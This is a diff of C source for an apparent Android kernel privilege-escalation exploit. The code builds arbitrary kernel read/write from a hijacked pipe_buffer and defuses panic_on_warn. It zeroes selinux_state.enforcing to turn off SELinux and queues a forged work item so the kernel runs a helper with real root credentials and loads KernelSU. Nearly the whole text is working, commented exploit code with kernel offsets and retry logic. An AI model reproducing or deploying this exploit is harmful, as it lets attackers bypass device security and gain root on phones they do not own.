-    int master_fd = posix_openpt(O_RDWR | O_NOCTTY | O_CLOEXEC);
-    int slave_fd;
+    unsigned long long phys, pfn;
+    struct plant_res r;
+    size_t got = 0;
 
-    if (master_fd < 0 || grantpt(master_fd) != 0 ||
-        unlockpt(master_fd) != 0 ||
-        ptsname_r(master_fd, slave_name, sizeof(slave_name)) != 0)
+    if (addr < LINEAR_MAP_BASE || addr >= 0xffffffc000000000ULL)
+        return -1;
+    phys = addr - LINEAR_MAP_BASE;
+    pfn = phys >> 12;
+    g_pipe_target_page = VMEMMAP_BASE +
+        (pfn - (MEMSTART_ADDR >> 12)) * STRUCT_PAGE_SIZE;
+    g_pipe_target_off = (unsigned int)(phys & 0xfffULL);
+    g_pipe_write = 0;
+    memset(&r, 0, sizeof(r));
+    for (int a = 0; a < 3 && !r.ok; a++)
     {
-        if (master_fd >= 0)
-            close(master_fd);
-        return 0;
+        logf("[+] kread addr=%#llx spage=%#llx off=%#x try=%d\n", addr,
+             g_pipe_target_page, g_pipe_target_off, a + 1);
+        run_plant(g_pipe_addr + PIPE_INFO_BUF_OFF, 1, 6, &r, raw, 0);
     }
-    slave_fd = open(slave_name, O_RDWR | O_NOCTTY | O_CLOEXEC);
-    if (slave_fd < 0)
+    if (!r.ok)
+        return -1;
+    if (g_pipe_target_off + len > 0x1000)
+        len = 0x1000 - g_pipe_target_off;
+    while (got < len)
     {
-        close(master_fd);
-        return 0;
+        ssize_t n = read(fd, (unsigned char *)buf + got, len - got);
+
+        if (n < 0)
+        {
+            if (errno == EINTR)
+                continue;
+            return -1;
+        }
+        if (n == 0)
+            break;
+        got += (size_t)n;
     }
-    close(master_fd);
-    close(slave_fd);
-    return 1;
+    return (int)got;
 }
 
-/*
- * umhpipe chain (RiosWesley/SamTimer design): the timer plant gives one
- * controlled 8-byte write, which is used to point pipe->bufs at a fake
- * pipe_buffer and thereby build a stable kernel read/write primitive on a
- * user page.  That primitive reads system_unbound_wq -> dfl_pwq ->
- * worker_pool and links a fake work_struct whose func is
- * call_usermodehelper_exec_work: the kernel then spawns our helper with a
- * genuine root cred -- no cred forgery, no DEFEX race, and the helper's
- * death is an ordinary exit.
- */
-static int umhpipe_main(unsigned char *raw)
+static void user_buf_set(unsigned char *page, unsigned long long spage,
+                         unsigned int off, unsigned int len,
+                         unsigned int flags)
 {
-    struct plant_res r;
-    int pf[2] = {-1, -1};
-    char ch;
-    long n;
-    unsigned char *mark = (unsigned char *)MAP_FAILED;
-    unsigned long long mark_va = 0; /* mark's linear (kernel) alias */
-    unsigned long long marker_pfn = 0;
-    unsigned long long wq = 0, pwq = 0, pool = 0, val = 0;
-    unsigned long long wl_next = 0, wl_prev = 0;
-    unsigned int nw = 0, ni = 0;
-    unsigned char kb[0x400];
-    unsigned long long sym_alias;
-    int ready = 0;
+    unsigned char *b = page + PIPE_BUF_FAKE_OFF;
 
-    write_ksu_script();
-    write_umh_script();
-    ensure_pool();
-    ensure_raw();
-    drain_timers();
-    memset(&r, 0, sizeof(r));
+    *(unsigned long long *)(b + 0x00) = spage;
+    *(unsigned int *)(b + 0x08) = off;
+    *(unsigned int *)(b + 0x0c) = len;
+    *(unsigned long long *)(b + 0x10) =
+        ANON_PIPE_BUF_OPS_STATIC + g_slide;
+    *(unsigned int *)(b + 0x18) = flags;
+}
 
-    /*
-     * e1s runs with panic_on_warn=1; the self-parent (RB_EMPTY_NODE)
-     * plants take timerqueue_del()'s WARN_ON_ONCE, so the warning must be
-     * defused before the first plant.  The stage script restores it.
-     */
-    if (stage_write(0, 0, "panic_on_warn", raw, NULL, PANIC_ON_WARN_STATIC))
-        park_forever("panic_on_warn pre-plant failed");
+static int user_pipe_read(int fd, unsigned char *page,
+                          unsigned long long addr, void *buf, size_t len)
+{
+    unsigned long long phys = addr - LINEAR_MAP_BASE;
+    unsigned long long pfn = phys >> 12;
+    unsigned long long spage = VMEMMAP_BASE +
+        (pfn - (MEMSTART_ADDR >> 12)) * STRUCT_PAGE_SIZE;
+    unsigned int off = (unsigned int)(phys & 0xfffULL);
+    size_t got = 0;
 
-    /*
-     * Pre-fault the VMA/page-table before the trace, free the data page
-     * with MADV_DONTNEED, then let the traced marker write allocate the
-     * data page.  The first mm_page_alloc for this pid is therefore the
-     * marker page, not a page table or a pipe buffer page.
-     */
-    mark = mmap(NULL, 0x1000, PROT_READ | PROT_WRITE,
-                MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
-    if (mark != MAP_FAILED)
+    if (addr < LINEAR_MAP_BASE || addr >= 0xffffffc000000000ULL)
+        return -1;
+    if (off + len > 0x1000)
+        len = 0x1000 - off;
+    user_buf_set(page, spage, off, 0x1000, 0);
+    while (got < len)
     {
-        (void)madvise(mark, 0x1000, MADV_DONTFORK);
-        *(unsigned long long *)mark = 0xdeadbeefdeadbeefULL;
-        (void)madvise(mark, 0x1000, MADV_DONTNEED);
-    }
-    /* Leave exactly one byte queued so pipe->tail == 1: the fake
-     * pipe_buffer then lives at node+0x28 (buffer slot 1). */
-    for (int pa = 0; pa < 3 && !g_pipe_addr; pa++)
-    {
-        if (pa)
+        ssize_t n = read(fd, (unsigned char *)buf + got, len - got);
+
+        if (n < 0)
         {
-            if (pf[0] >= 0)
-                close(pf[0]);
-            if (pf[1] >= 0)
-                close(pf[1]);
-            pf[0] = pf[1] = -1;
-            logf("[+] pipe leak retry %d\n", pa + 1);
-        }
-        set_pipe_events(1);
-        trace_start();
-        if (mark != MAP_FAILED)
-            *(unsigned long long *)mark = 0x1122334455667788ULL;
-        if (pipe(pf) != 0)
-            park_forever("pipe() failed");
-        (void)!write(pf[1], "A", 1);
-        (void)!read(pf[0], &ch, 1);
-        (void)!write(pf[1], "A", 1);
-        usleep(20000);
-        trace_stop();
-        set_pipe_events(0);
-        n = read_cpu(g_cpu, raw, 48u << 20);
-        logf("[+] piperead trace n=%ld\n", n);
-        if (n > 0)
-            scan_pipe_alloc(raw, (size_t)n, getpid());
-    }
-    if (!g_pipe_addr)
-        park_forever("pipe addr leak failed");
-    logf("[+] pipe=%#llx fds=%d/%d\n", g_pipe_addr, pf[0], pf[1]);
-    {
-        unsigned long long upfn = 0;
-        unsigned long long cands[16];
-        int pc = 0;
-
-        if (n > 0)
-            pc = scan_page_alloc_pfns(raw, (size_t)n, getpid(),
-                                      cands, 16);
-        if (pc > 0)
-            upfn = cands[0];
-        logf("[+] pipe user pfn=%#llx recs=%d\n", upfn, pc);
-        if (!upfn)
-            park_forever("user page pfn leak failed");
-        marker_pfn = upfn;
-
-        /*
-         * The first order-0 allocation is not guaranteed to be our
-         * marker page (page tables/pipe pages can land first).  Read the
-         * marker value back from each candidate through the pipe plant
-         * before trusting its pfn.
-         */
-        {
-            unsigned long long verified = 0;
-
-            for (int k = 0; k < pc && k < 16; k++)
-            {
-                struct plant_res vr;
-                unsigned long long mval = 0;
-                ssize_t rn;
-                unsigned long long pfn = cands[k];
-                int vok = 0;
-
-                for (int tr = 0; tr < 3 && !vok; tr++)
-                {
-                    memset(&vr, 0, sizeof(vr));
-                    g_pipe_target_page =
-                        spage_of_linear(g_base + (pfn << 12));
-                    g_pipe_target_off = 0;
-                    g_pipe_write = 0;
-                    logf("[+] verify marker candidate %d pfn=%#llx "
-                         "try=%d\n", k, pfn, tr + 1);
-                    run_plant(g_pipe_addr + PIPE_INFO_BUF_OFF, 1, 6, &vr,
-                              raw, 0);
-                    if (vr.ok)
-                        vok = 1;
-                    else if (!vr.retry)
-                        break;
-                }
-                if (!vok)
-                    continue;
-                errno = 0;
-                rn = read(pf[0], &mval, sizeof(mval));
-                logf("[+] marker candidate %d read n=%zd val=%#llx\n",
-                     k, rn, mval);
-                if (rn == 8 && mval == 0x1122334455667788ULL)
-                {
-                    verified = pfn;
-                    break;
-                }
-            }
-            if (!verified)
-                park_forever("marker pfn verify failed");
-            marker_pfn = verified;
-            logf("[+] marker pfn verified=%#llx\n", marker_pfn);
-        }
-    }
-
-    /*
-     * Bootstrap: one plant whose fake pipe_buffer points at the pipe's own
-     * page with CAN_MERGE; the 8-byte write then merges the user page's
-     * linear address into pipe->bufs.  From then on pipe->bufs points at
-     * our user page, which is stable, and all reads/writes edit the fake
-     * pipe_buffer there from userspace.  No more fragile plants.
-     */
-    {
-        unsigned long long pipe_page = g_pipe_addr & ~0xfffULL;
-        unsigned int pipe_off =
-            (unsigned int)((g_pipe_addr + PIPE_INFO_BUF_OFF) & 0xfffULL);
-        int bn, berr;
-
-        if (mark == (unsigned char *)MAP_FAILED || !marker_pfn ||
-            !g_slide_set)
-            park_forever("umh missing bootstrap state");
-        mark_va = g_base + (marker_pfn << 12);
-        memset(mark, 0, 0x1000);
-        user_buf_set(mark, spage_of_linear(pipe_page), pipe_off, 0, 0x10);
-        g_pipe_target_page = spage_of_linear(pipe_page);
-        g_pipe_target_off = pipe_off;
-        g_pipe_write = 1;
-        logf("[+] umh bootstrap plant pipe=%#llx page=%#llx off=%#x "
-             "mark=%p markva=%#llx pfn=%#llx\n", g_pipe_addr, pipe_page,
-             pipe_off, mark, mark_va, marker_pfn);
-        for (int ba = 0; ba < 5 && !r.ok; ba++)
-        {
-            memset(&r, 0, sizeof(r));
-            run_plant(g_pipe_addr + PIPE_INFO_BUF_OFF, 1, 6, &r, raw, 0);
-            if (!r.ok && !r.retry)
-                break;
-        }
-        if (!r.ok)
-            park_forever("umh bootstrap plant failed");
-        errno = 0;
-        bn = (int)write(pf[1], &mark_va, sizeof(mark_va));
-        berr = errno;
-        logf("[+] umh pipe->bufs=%#llx write n=%d errno=%d orig=%#llx\n",
-             mark_va, bn, berr, g_pipe_bufs);
-        if (bn != (int)sizeof(mark_va))
-            park_forever("umh pipe bufs bootstrap failed");
-    }
-
-    /* All following operations use the user-page fake buffer.  The kernel
-     * phys base is a bootloader constant; validate it read-only -- only a
-     * candidate whose wq slot reads back as a linear pointer is accepted,
-     * and nothing is written until it matches. */
-    {
-        static const unsigned long long cands[] = { KERNEL_PHYS_CANDIDATES };
-        int found = 0;
-
-        for (unsigned i = 0;
-             i < sizeof(cands) / sizeof(cands[0]) && !found; i++)
-        {
-            g_kimage_phys = cands[i] + g_slide;
-            sym_alias = alias_of_kimg(SYSTEM_UNBOUND_WQ_STATIC);
-            if (user_pipe_read(pf[0], mark, sym_alias, &wq, 8) != 8)
+            if (errno == EINTR)
                 continue;
-            logf("[+] umh phys-cand %#llx -> wq=%#llx\n", cands[i], wq);
-            if (wq >= g_base && wq < 0xffffffc000000000ULL)
-                found = 1;
+            return -1;
         }
-        if (!found)
-            park_forever("umh bad wq (no kernel phys candidate matched)");
-    }
-    logf("[+] umh wq=%#llx (kimage_phys=%#llx)\n", wq, g_kimage_phys);
-    if (user_pipe_read(pf[0], mark, wq, kb, 0x200) != 0x200)
-        park_forever("umh wq page read failed");
-    pwq = *(unsigned long long *)(kb + WQ_DFL_PWQ_OFF);
-    logf("[+] umh pwq=%#llx (dfl_pwq off %#x)\n", pwq, WQ_DFL_PWQ_OFF);
-    if (pwq < g_base || pwq >= 0xffffffc000000000ULL)
-        park_forever("umh bad pwq");
-    if (user_pipe_read(pf[0], mark, pwq, kb, 0x100) != 0x100)
-        park_forever("umh pwq page read failed");
-    pool = *(unsigned long long *)(kb + PWQ_POOL_OFF);
-    val = *(unsigned long long *)(kb + PWQ_WQ_OFF);
-    if (val != wq)
-        park_forever("umh pwq->wq mismatch");
-    logf("[+] umh pool=%#llx\n", pool);
-    if (pool < g_base || pool >= 0xffffffc000000000ULL)
-        park_forever("umh bad pool");
-    for (int t = 0; t < 6; t++)
-    {
-        if (user_pipe_read(pf[0], mark, pool, kb, 0x80) != 0x80)
-            park_forever("umh pool page read failed");
-        wl_next = *(unsigned long long *)(kb + POOL_WORKLIST_OFF);
-        wl_prev = *(unsigned long long *)(kb + POOL_WORKLIST_OFF + 8);
-        nw = *(unsigned int *)(kb + POOL_NR_WORKERS_OFF);
-        ni = *(unsigned int *)(kb + POOL_NR_IDLE_OFF);
-        if (wl_next == pool + POOL_WORKLIST_OFF &&
-            wl_prev == pool + POOL_WORKLIST_OFF && ni > 0)
+        if (n == 0)
             break;
-        logf("[+] umh pool busy t=%d next=%#llx prev=%#llx "
-             "workers=%u idle=%u\n", t, wl_next, wl_prev, nw, ni);
-        usleep(100000);
+        got += (size_t)n;
     }
-    logf("[+] umh worklist next=%#llx prev=%#llx workers=%u idle=%u\n",
-         wl_next, wl_prev, nw, ni);
-    if (wl_next != pool + POOL_WORKLIST_OFF ||
-        wl_prev != pool + POOL_WORKLIST_OFF || ni == 0)
-        park_forever("umh pool busy");
+    return (int)got;
+}
 
-    if (g_umh_dry)
+static int user_pipe_write(int fd, unsigned char *page,
+                           unsigned long long addr, const void *buf,
+                           size_t len)
+{
+    unsigned long long phys;
+    unsigned long long pfn;
+    unsigned long long spage;
+    unsigned int off;
+    ssize_t n;
+    int e;
+
+    if (addr >= KERNEL_VA_BASE && addr < KERNEL_VA_BASE + 0x4000000ULL)
     {
-        /* Restore pipe->bufs before parking: nothing else will. */
-        if (g_pipe_bufs)
-            user_pipe_write(pf[1], mark, g_pipe_addr + PIPE_INFO_BUF_OFF,
-                            &g_pipe_bufs, sizeof(g_pipe_bufs));
-        logf("[+] UMH_DRY_READY wq=%#llx pwq=%#llx pool=%#llx\n",
-             wq, pwq, pool);
-        park_forever("umh dry run -- offsets validated, not injecting");
+        phys = KERNEL_PHYS_LOAD + (addr - KERNEL_VA_BASE);
+        addr = LINEAR_MAP_BASE + phys;
     }
-
-    if (access(ROOT_UMH_PATH, X_OK) != 0)
-        park_forever("umh helper " ROOT_UMH_PATH
-                     " missing (stage it first)");
-    /*
-     * Injection (BuSung-dev/Root-My-Galaxy reference design): the fake
-     * work uses the REAL pwq -- work->data = pwq | color<<4 | 5 -- and
-     * the real pwq's counters are incremented exactly like __queue_work
-     * does, so no fake pool_workqueue is needed.  The list publish is two
-     * ordered single-pointer writes (prev first, then next) so a worker
-     * never observes a half-linked node.  Everything the kernel follows
-     * is a linear address; the bytes themselves live in our user page.
-     */
-    unsigned long long pub_entry = 0, pub_worklist = 0;
-    unsigned long long rb_inflight_addr = 0;
-    unsigned int rb_inf = 0, rb_act = 0, rb_ref = 0;
-    {
-        unsigned long long work = mark_va + 0x100;
-        unsigned long long entry = work + WORK_ENTRY_OFF;
-        unsigned long long data = mark_va + ROOT_UMH_DATA_OFF;
-        unsigned long long worklist = pool + POOL_WORKLIST_OFF;
-        struct umh_kernel_data ud;
-        unsigned long long *w;
-        unsigned int color = 0, refcnt = 0, nr_active = 0, max_active = 0;
-        unsigned int nr_inflight = 0, v32;
-        unsigned long long inflight_addr;
-        unsigned char zero = 0;
-        unsigned long long n8;
-        int sn, wn;
-
-        if (user_pipe_read(pf[0], mark, pwq + PWQ_WORK_COLOR_OFF,
-                           &color, 4) != 4 ||
-            user_pipe_read(pf[0], mark, pwq + PWQ_REFCNT_OFF,
-                           &refcnt, 4) != 4 ||
-            user_pipe_read(pf[0], mark, pwq + PWQ_NR_ACTIVE_OFF,
-                           &nr_active, 4) != 4 ||
-            user_pipe_read(pf[0], mark, pwq + PWQ_MAX_ACTIVE_OFF,
-                           &max_active, 4) != 4)
-            park_forever("umh pwq state read failed");
-        if (color >= 16 || refcnt == 0 || nr_active >= max_active)
-            park_forever("umh bad pwq state");
-        inflight_addr = pwq + PWQ_NR_IN_FLIGHT_OFF +
-                        (unsigned long long)color * 4;
-        if (user_pipe_read(pf[0], mark, inflight_addr,
-                           &nr_inflight, 4) != 4)
-            park_forever("umh nr_inflight read failed");
-        logf("[+] umh pwq state color=%u refcnt=%u active=%u/%u "
-             "inflight=%u\n", color, refcnt, nr_active, max_active,
-             nr_inflight);
-
-        memset(&ud, 0, sizeof(ud));
-        snprintf(ud.path, sizeof(ud.path), "%s", ROOT_UMH_PATH);
-        snprintf(ud.path + 16, sizeof(ud.path) - 16, "%s",
-                 ROOT_UMH_ARG);
-        snprintf(ud.uid, sizeof(ud.uid), "%u", (unsigned)getuid());
-        {
-            unsigned long long completion_addr =
-                data + __builtin_offsetof(struct umh_kernel_data,
-                                          completion);
-            unsigned long long path_addr =
-                data + __builtin_offsetof(struct umh_kernel_data, path);
-            unsigned long long arg_addr =
-                data + __builtin_offsetof(struct umh_kernel_data, arg);
-            unsigned long long uid_addr =
-                data + __builtin_offsetof(struct umh_kernel_data, uid);
-            unsigned long long argv_addr =
-                data + __builtin_offsetof(struct umh_kernel_data, argv);
-
-            ud.completion.next = completion_addr +
-                __builtin_offsetof(struct umh_completion, next);
-            ud.completion.prev = ud.completion.next;
-            ud.argv[0] = path_addr;
-            ud.argv[1] = path_addr + 16;
-            ud.argv[2] = 0;
-            ud.argv[3] = 0;
-            ud.envp[0] = 0;
-        }
-        memcpy((unsigned char *)mark + ROOT_UMH_DATA_OFF, &ud,
-               sizeof(ud));
-        w = (unsigned long long *)((unsigned char *)mark + 0x100);
-        memset(w, 0, 0x70);
-        w[0] = pwq | ((unsigned long long)color << 4) | 5;
-        w[1] = worklist;
-        w[2] = worklist;
-        w[3] = UMH_EXEC_WORK_STATIC + g_slide; /* func */
-        w[6] = data + __builtin_offsetof(struct umh_kernel_data,
-                                         completion);
-        w[7] = data + __builtin_offsetof(struct umh_kernel_data, path);
-        w[8] = data + __builtin_offsetof(struct umh_kernel_data, argv);
-        w[9] = data + __builtin_offsetof(struct umh_kernel_data, envp);
-        /* wait = 0 (UMH_NO_WAIT): the kernel kfree's the info after exec. */
-        *(int *)((unsigned char *)w + 48 + 32) = 0;
-
-        /*
-         * SELinux permissive for the helper's late-load: a precise one
-         * byte zero of selinux_state.enforcing -- initialized (+2) is
-         * never touched.  Verified from userspace right after.
-         */
-        {
-            char enf[8] = "?";
-            int efd;
-
-            efd = open("/sys/fs/selinux/enforce", O_RDONLY);
-            if (efd >= 0)
-            {
-                (void)read(efd, enf, sizeof(enf) - 1);
-                close(efd);
-            }
-            logf("[+] umh enforce before=%c\n", enf[0]);
-        }
-        sn = user_pipe_write(pf[1], mark,
-                             SELINUX_STATE_STATIC + g_slide, &zero, 1);
-        {
-            char enf[8] = "?";
-            int efd;
-
-            efd = open("/sys/fs/selinux/enforce", O_RDONLY);
-            if (efd >= 0)
-            {
-                (void)read(efd, enf, sizeof(enf) - 1);
-                close(efd);
-            }
-            logf("[+] umh selinux write n=%d enforce now=%c\n", sn,
-                 enf[0]);
-        }
-
-        /* __queue_work-equivalent accounting on the real pwq. */
-        v32 = nr_inflight + 1;
-        wn = user_pipe_write(pf[1], mark, inflight_addr, &v32, 4);
-        v32 = nr_active + 1;
-        wn += user_pipe_write(pf[1], mark, pwq + PWQ_NR_ACTIVE_OFF, &v32, 4);
-        v32 = refcnt + 1;
-        wn += user_pipe_write(pf[1], mark, pwq + PWQ_REFCNT_OFF, &v32, 4);
-        logf("[+] umh counters written n=%d\n", wn);
-        pub_entry = entry;
-        pub_worklist = worklist;
-        rb_inflight_addr = inflight_addr;
-        rb_inf = nr_inflight;
-        rb_act = nr_active;
-        rb_ref = refcnt;
-
-        /*
-         * Publish: prev first (the list still reads empty when walked
-         * from next), verify, then next is the publish point.  A real
-         * queue_work can land between the busy-check and the prev write;
-         * the old prev is restored in that case, because a half-linked
-         * head makes the worker's list_del on that work trip
-         * __list_del_entry_valid -- a guaranteed panic.
-         */
-        n8 = entry;
-        {
-            unsigned long long old_prev = 0, chk = 0;
-
-            if (user_pipe_read(pf[0], mark, worklist + 8,
-                               &old_prev, 8) != 8)
-                park_forever("umh worklist prev read failed");
-            if (old_prev != worklist)
-                park_forever("umh worklist busy before publish");
-            wn = user_pipe_write(pf[1], mark, worklist + 8, &n8, 8);
-            if (user_pipe_read(pf[0], mark, worklist, &chk, 8) != 8 ||
-                chk != worklist)
-            {
-                unsigned int rv32;
-
-                user_pipe_write(pf[1], mark, worklist + 8, &old_prev, 8);
-                rv32 = rb_inf;
-                user_pipe_write(pf[1], mark, rb_inflight_addr, &rv32, 4);
-                rv32 = rb_act;
-                user_pipe_write(pf[1], mark, pwq + PWQ_NR_ACTIVE_OFF,
-                                &rv32, 4);
-                rv32 = rb_ref;
-                user_pipe_write(pf[1], mark, pwq + PWQ_REFCNT_OFF,
-                                &rv32, 4);
-                park_forever("umh worklist busy before publish "
-                             "(prev + counters rolled back)");
-            }
-        }
-        wn += user_pipe_write(pf[1], mark, worklist, &n8, 8);
-        logf("[+] umh user work=%#llx entry=%#llx data=%#llx "
-             "func=%#llx wl=%#llx publish=%d\n",
-             work, entry, data, UMH_EXEC_WORK_STATIC + g_slide,
-             worklist, wn);
-    }
-    /*
-     * Wake an idle pool worker: opening and closing a pty pair queues tty
-     * hangup works on system_unbound_wq (the reference kick), which wakes
-     * a worker that then processes our linked item.
-     */
-    for (int round = 0; round < 8 && !ready; round++)
-    {
-        int wk = wake_system_unbound();
-
-        if (round < 2 || wk == 0)
-            logf("[+] umh wake round=%d pty=%d\n", round, wk);
-        for (int j = 0; j < 250; j++)
-        {
-            if (access("/data/local/tmp/samtimer/umh-action.log", F_OK) == 0)
-            {
-                ready = 1;
-                break;
-            }
-            usleep(40000);
-        }
-    }
-    logf(ready ? "UMHPIPE_STARTED\n" : "UMHPIPE_MISSING\n");
-    {
-        /* Diagnostics read straight from our own mapping: the kernel
-         * writes sub_info->retval (+0x54) and completion.done (+0x800)
-         * through the linear alias of this very page, and the page is
-         * ours to read -- no pipe primitive needed (which may have been
-         * clobbered by then). */
-        int rv = *(int *)(mark + 0x154);
-        unsigned int done = *(unsigned int *)(mark + 0x800);
-        unsigned long long fb0 = *(unsigned long long *)(mark + 0x28);
-        unsigned long long fb2 = *(unsigned long long *)(mark + 0x38);
-
-        logf("[+] umh sub_info retval=%d completion.done=%u\n", rv, done);
-        logf("[+] umh fake buf page=%#llx off/len=%#llx\n", fb0, fb2);
-        logf("[+] umh work data=%#llx next=%#llx prev=%#llx func=%#llx\n",
-             *(unsigned long long *)(mark + 0x100),
-             *(unsigned long long *)(mark + 0x108),
-             *(unsigned long long *)(mark + 0x110),
-             *(unsigned long long *)(mark + 0x118));
-    }
-    if (!ready && pub_entry)
-    {
-        /*
-         * The work may still be linked in the pool worklist.  Exiting
-         * with it linked is a guaranteed panic: our user page goes away
-         * and the next worker to touch the pool walks freed memory.
-         * Unlink it with a proper list_del (other works may sit behind
-         * it) and roll the pwq counters back.
-         */
-        unsigned long long cur = 0, nxt = 0, prv = 0;
-        unsigned int v32r;
-
-        if (user_pipe_read(pf[0], mark, pub_worklist, &cur, 8) == 8 &&
-            cur == pub_entry)
-        {
-            nxt = *(unsigned long long *)(mark + 0x108);
-            prv = *(unsigned long long *)(mark + 0x110);
-            /* next->prev = prev; prev->next = next */
-            user_pipe_write(pf[1], mark, nxt + 8, &prv, 8);
-            user_pipe_write(pf[1], mark, prv, &nxt, 8);
-            v32r = rb_inf;
-            user_pipe_write(pf[1], mark, rb_inflight_addr, &v32r, 4);
-            v32r = rb_act;
-            user_pipe_write(pf[1], mark,
-                            pwq + PWQ_NR_ACTIVE_OFF, &v32r, 4);
-            v32r = rb_ref;
-            user_pipe_write(pf[1], mark, pwq + PWQ_REFCNT_OFF, &v32r, 4);
-            logf("[+] umh work unlinked next=%#llx prev=%#llx "
-                 "+ counters rolled back\n", nxt, prv);
-        }
-        else
-            logf("[+] umh work already consumed (list next=%#llx)\n", cur);
-    }
-    /*
-     * Restore the original pipe-buffer array so a later process teardown
-     * frees a valid kmalloc object instead of the user page.
-     */
-    if (g_pipe_bufs)
-        user_pipe_write(pf[1], mark, g_pipe_addr + PIPE_INFO_BUF_OFF,
-                        &g_pipe_bufs, sizeof(g_pipe_bufs));
-    else
-        logf("[!] umh original pipe bufs not leaked; skip restore\n");
-
-    /* The helper (real root cred) runs the stage script; wait for it. */
-    {
-        int ksu_ok = 0;
-
-        for (int i = 0; i < 200; i++)
-        {
-            FILE *mf = fopen("/proc/modules", "r");
-            char line[256];
-
-            ksu_ok = 0;
-            if (mf)
-            {
-                while (fgets(line, sizeof(line), mf))
-                    if (!strncmp(line, "kernelsu", 8))
-                        ksu_ok = 1;
-                fclose(mf);
-            }
-            if (ksu_ok)
-                break;
-            usleep(100000);
-        }
-        if (ksu_ok)
-            logf("KSU_LOADED\n");
-        else
-            logf("KSU_MISSING\n");
-    }
-    logf("[+] umhpipe done held=%d ready=%d\n", g_held, ready);
-    if (g_held)
-        park_forever("zombies held");
-    if (!ready && pub_entry)
-        park_forever("umh work pending -- holding the page (do not kill)");
-    return 0;
+    if (addr < LINEAR_MAP_BASE || addr >= 0xffffffc000000000ULL)
+        return -1;
+    phys = addr - LINEAR_MAP_BASE;
+    pfn = phys >> 12;
+    spage = VMEMMAP_BASE +
+        (pfn - (MEMSTART_ADDR >> 12)) * STRUCT_PAGE_SIZE;
+    off = (unsigned int)(phys & 0xfffULL);
+    if (off + len > 0x1000)
+        len = 0x1000 - off;
+    user_buf_set(page, spage, off, 0, 0x10); /* CAN_MERGE */
+    errno = 0;
+    n = write(fd, buf, len);
+    e = errno;
+    logf("[+] user_pipe_write addr=%#llx off=%#x n=%zd errno=%d\n",
+         addr, off, n, e);
+    return (int)n;
 }
 
 int main(int argc, char **argv)
 {
     unsigned char *raw;
-    int shell_mode = 0, leak_only = 0, ids_only = 0;
+    int shell_mode = 0, leak_only = 0, ids_only = 0, ksu_mode = 0;
+    int pipeleak_mode = 0, piperead_mode = 0, ipctest_mode = 0;
+    int readwq_mode = 0, readaddr_mode = 0, pipewrite_mode = 0;
     int umhpipe_mode = 0;
 
     setvbuf(stdout, NULL, _IONBF, 0);
-    /*
-     * Detach from the caller's session/process group immediately: when the
-     * Shizuku UserService that spawned us is torn down it kills its process
-     * group, and our death would let init reap the held zombies (stale
-     * timer nodes) -- a guaranteed kernel panic.  From our own session only
-     * a direct kill or reboot can end us.
-     */
-    (void)setsid();
     if (argc > 1 && !strcmp(argv[1], "wait"))
         return wait_child_main(argc > 2 ? argv[2] : "verify");
     if (argc > 1 && !strcmp(argv[1], "setshell"))
         return setshell_main(argc > 2 ? argv[2] : "shell");
     if (argc > 1 && !strcmp(argv[1], "setksu"))
         return setksu_main();
-    if (argc > 1 && !strcmp(argv[1], "--umh"))
-        return setksu_main();
 
     if (argc > 1 && !strcmp(argv[1], "shell"))
         shell_mode = 1;
+    if (argc > 1 && !strcmp(argv[1], "ksu"))
+        ksu_mode = 1;
     if (argc > 1 && !strcmp(argv[1], "leak"))
         leak_only = 1;
     if (argc > 1 && !strcmp(argv[1], "ids"))
         ids_only = 1;
-    if (argc > 1 && !strcmp(argv[1], "fake"))
-        g_fake_stage = 1;
-    if (argc > 1 && !strcmp(argv[1], "umh"))
-        g_umh_stage = 1;
+    if (argc > 1 && !strcmp(argv[1], "pipeleak"))
+        pipeleak_mode = 1;
+    if (argc > 1 && !strcmp(argv[1], "piperead"))
+        piperead_mode = 1;
+    if (argc > 1 && !strcmp(argv[1], "readwq"))
+        readwq_mode = 1;
+    if (argc > 1 && !strcmp(argv[1], "pipewrite"))
+        pipewrite_mode = 1;
     if (argc > 1 && !strcmp(argv[1], "umhpipe"))
         umhpipe_mode = 1;
     if (argc > 1 && !strcmp(argv[1], "umhread"))
     {
         umhpipe_mode = 1;
         g_umh_dry = 1;
+    }
+    if (argc > 2 && !strcmp(argv[1], "readaddr"))
+    {
+        readaddr_mode = 1;
+        g_read_addr = strtoull(argv[2], NULL, 0);
+    }
+    if (argc > 1 && !strcmp(argv[1], "ipctest"))
+        ipctest_mode = 1;
+    if (argc > 1 && !strcmp(argv[1], "fake"))
+        g_fake_stage = 1;
+    if (argc > 1 && !strcmp(argv[1], "umh"))
+    {
+        g_umh_stage = 1;
+        /* Route past the real-cred zero-write branch into the UMH branch. */
+        g_fake_stage = 1;
     }
 
     raw = malloc(48u << 20);
@@ -3820,19 +3074,60 @@ int main(int argc, char **argv)
     kick_rss();
     usleep(50000);
 
+    if (pipeleak_mode)
     {
-        int disc_ok = 0;
+        int pf[2];
+        char ch;
+        long n;
 
-        for (int t = 0; t < 3 && !disc_ok; t++)
+        trace_start();
+        if (pipe(pf) == 0)
         {
-            if (discover_page_types(raw) == 0)
-                disc_ok = 1;
-            else
-                logf("[-] page type discovery retry %d\n", t + 1);
+            (void)!write(pf[1], "A", 1);
+            (void)!read(pf[0], &ch, 1);
+            (void)!write(pf[1], "A", 1);
         }
-        if (!disc_ok)
-            return 1;
+        usleep(20000);
+        trace_stop();
+        n = read_cpu(g_cpu, raw, 48u << 20);
+        logf("[pipeleak] n=%ld\n", n);
+        if (n > 0)
+            scan_pipe_alloc(raw, (size_t)n, getpid());
+        return 0;
     }
+
+    if (ipctest_mode)
+    {
+        struct
+        {
+            long mtype;
+            char mtext[64];
+        } m;
+        int q, r, rn;
+
+        memset(&m, 0, sizeof(m));
+        errno = 0;
+        q = msgget(IPC_PRIVATE, IPC_CREAT | 0600);
+        logf("[ipc] msgget=%d errno=%d\n", q, errno);
+        if (q >= 0)
+        {
+            m.mtype = 1;
+            memset(m.mtext, 'A', sizeof(m.mtext));
+            errno = 0;
+            r = msgsnd(q, &m, sizeof(m.mtext), 0);
+            logf("[ipc] msgsnd=%d errno=%d\n", r, errno);
+            memset(&m, 0, sizeof(m));
+            errno = 0;
+            rn = msgrcv(q, &m, sizeof(m.mtext), 0, 0);
+            logf("[ipc] msgrcv=%d errno=%d type=%ld first=%02x\n",
+                 rn, errno, m.mtype, (unsigned char)m.mtext[0]);
+            (void)msgctl(q, IPC_RMID, NULL);
+        }
+        return 0;
+    }
+
+    if (discover_page_types(raw) != 0)
+        return 1;
     if (ids_only)
         return 0;
 
@@ -3843,16 +3138,7 @@ int main(int argc, char **argv)
         return 1;
     }
     prefill_timers(PREFILL_TIMERS);
-
